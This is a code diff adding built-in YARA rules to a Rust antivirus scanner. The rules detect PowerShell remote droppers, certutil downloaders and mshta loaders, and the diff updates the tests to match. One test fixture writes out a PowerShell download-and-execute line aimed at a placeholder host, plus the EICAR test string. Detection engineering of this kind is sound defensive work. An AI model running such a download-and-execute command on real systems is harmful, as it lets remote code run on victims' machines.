@@ -67,6 +67,47 @@ pub struct ScanHistoryRecord {
 
 const EICAR_SHA256: &str = "275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f";
 
+const BUILTIN_YARA_RULES: &str = r#"
+rule ClearGuard_PS_Remote_Dropper {
+    strings:
+        $iex1 = "Invoke-Expression" nocase
+        $iex2 = "iex(" nocase
+        $iex3 = "iex " nocase
+        $net1 = "http://" nocase
+        $net2 = "https://" nocase
+        $net3 = "DownloadString" nocase
+        $net4 = "DownloadFile" nocase
+        $b64  = "FromBase64String" nocase
+    condition:
+        any of ($iex*) and (any of ($net*) or $b64)
+}
+
+rule ClearGuard_Certutil_Downloader {
+    strings:
+        $c = "certutil" nocase
+        $u = "-urlcache" nocase
+        $h = "http" nocase
+    condition:
+        $c and $u and $h
+}
+
+rule ClearGuard_Mshta_Remote_Loader {
+    strings:
+        $m = "mshta" nocase
+        $h = "http" nocase
+        $s1 = "WScript.Shell" nocase
+        $s2 = "ActiveXObject" nocase
+    condition:
+        $m and $h and any of ($s*)
+}
+"#;
+
+pub fn compile_builtin_yara_rules() -> Option<yara_x::Rules> {
+    let mut compiler = yara_x::Compiler::new();
+    compiler.add_source(BUILTIN_YARA_RULES).ok()?;
+    Some(compiler.build())
+}
+
 #[derive(Debug, Serialize, Clone)]
 pub struct SignatureStats {
     pub total_signatures: i64,
@@ -94,6 +135,7 @@ fn load_signature_map(db: &DbState) -> std::collections::HashMap<String, String>
 pub fn evaluate_file(
     path: &Path,
     sig_map: Option<&std::collections::HashMap<String, String>>,
+    yara_rules: Option<&yara_x::Rules>,
 ) -> Option<(String, String)> {
     let meta = fs::metadata(path).ok()?;
     if !meta.is_file() || meta.len() > 50 * 1024 * 1024 {
@@ -125,21 +167,16 @@ pub fn evaluate_file(
         || lower_path.contains("\\.git\\");
 
     if !in_trusted_dir && matches!(ext.as_str(), "ps1" | "bat" | "cmd" | "vbs" | "hta") {
-        if let Ok(text) = fs::read_to_string(path) {
-            let lower = text.to_ascii_lowercase();
-            let has_remote_url = lower.contains("http://") || lower.contains("https://");
-            let has_iex = lower.contains("invoke-expression") || lower.contains("iex(") || lower.contains("iex ");
-            let has_download = lower.contains("downloadstring") || lower.contains("downloadfile") || lower.contains("invoke-webrequest");
-            let has_b64 = lower.contains("frombase64string");
-
-            if has_iex && (has_remote_url || has_download || has_b64) {
-                return Some((hash, "Heuristic.PowerShell.Dropper".to_string()));
-            }
-            if lower.contains("certutil -urlcache") && has_remote_url {
-                return Some((hash, "Heuristic.LOLBin.CertutilDownload".to_string()));
-            }
-            if lower.contains("mshta http") {
-                return Some((hash, "Heuristic.LOLBin.MshtaRemote".to_string()));
+        if let Some(rules) = yara_rules {
+            if meta.len() <= 10 * 1024 * 1024 {
+                if let Ok(bytes) = fs::read(path) {
+                    let mut yara_scanner = yara_x::Scanner::new(rules);
+                    if let Ok(scan_res) = yara_scanner.scan(&bytes) {
+                        if let Some(matched) = scan_res.matching_rules().next() {
+                            return Some((hash, format!("YARA.{}", matched.identifier())));
+                        }
+                    }
+                }
             }
         }
     }
@@ -221,6 +258,7 @@ pub fn start_scan(
     }
 
     let sig_map = Arc::new(load_signature_map(&db));
+    let yara_rules = Arc::new(compile_builtin_yara_rules());
     let cancel_flag = Arc::clone(&scanner.cancel_flag);
     let app_handle = app.clone();
 
@@ -256,7 +294,9 @@ pub fn start_scan(
                     },
                 );
             }
-            if let Some((sha256, threat_name)) = evaluate_file(path, Some(&sig_map)) {
+            if let Some((sha256, threat_name)) =
+                evaluate_file(path, Some(&sig_map), yara_rules.as_ref().as_ref())
+            {
                 threats.fetch_add(1, Ordering::Relaxed);
                 let _ = app_handle.emit(
                     "scan:threat_found",
@@ -401,8 +441,11 @@ pub fn spawn_download_watcher(app: AppHandle) {
                 let sig_map = app
                     .try_state::<DbState>()
                     .map(|db| load_signature_map(&db));
+                let yara_rules = compile_builtin_yara_rules();
 
-                if let Some((_hash, threat_name)) = evaluate_file(&path, sig_map.as_ref()) {
+                if let Some((_hash, threat_name)) =
+                    evaluate_file(&path, sig_map.as_ref(), yara_rules.as_ref())
+                {
                     if let Some(db_state) = app.try_state::<DbState>() {
                         if let Ok(conn) = db_state.conn.lock() {
                             let target_str = path.to_string_lossy().to_string();
@@ -636,19 +679,22 @@ mod tests {
         let dir = std::env::temp_dir().join("clearguard_scanner_test");
         let _ = fs::create_dir_all(&dir);
 
+        let yara_rules = compile_builtin_yara_rules();
+        assert!(yara_rules.is_some());
+
         let eicar_path = dir.join("eicar.txt");
         fs::write(
             &eicar_path,
             b"X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*",
         )
         .unwrap();
-        let res = evaluate_file(&eicar_path, None);
+        let res = evaluate_file(&eicar_path, None, yara_rules.as_ref());
         assert!(res.is_some());
         assert_eq!(res.unwrap().1, "EICAR-Test-File");
 
         let benign_ps1 = dir.join("benign.ps1");
         fs::write(&benign_ps1, b"Write-Output 'Hello World'\nGet-Date").unwrap();
-        assert!(evaluate_file(&benign_ps1, None).is_none());
+        assert!(evaluate_file(&benign_ps1, None, yara_rules.as_ref()).is_none());
 
         let dropper_ps1 = dir.join("dropper.ps1");
         fs::write(
@@ -656,9 +702,9 @@ mod tests {
             b"Invoke-Expression (New-Object Net.WebClient).DownloadString('http://example.invalid/p.ps1')",
         )
         .unwrap();
-        let dropper_res = evaluate_file(&dropper_ps1, None);
+        let dropper_res = evaluate_file(&dropper_ps1, None, yara_rules.as_ref());
         assert!(dropper_res.is_some());
-        assert_eq!(dropper_res.unwrap().1, "Heuristic.PowerShell.Dropper");
+        assert_eq!(dropper_res.unwrap().1, "YARA.ClearGuard_PS_Remote_Dropper");
 
         let _ = fs::remove_dir_all(&dir);
     }
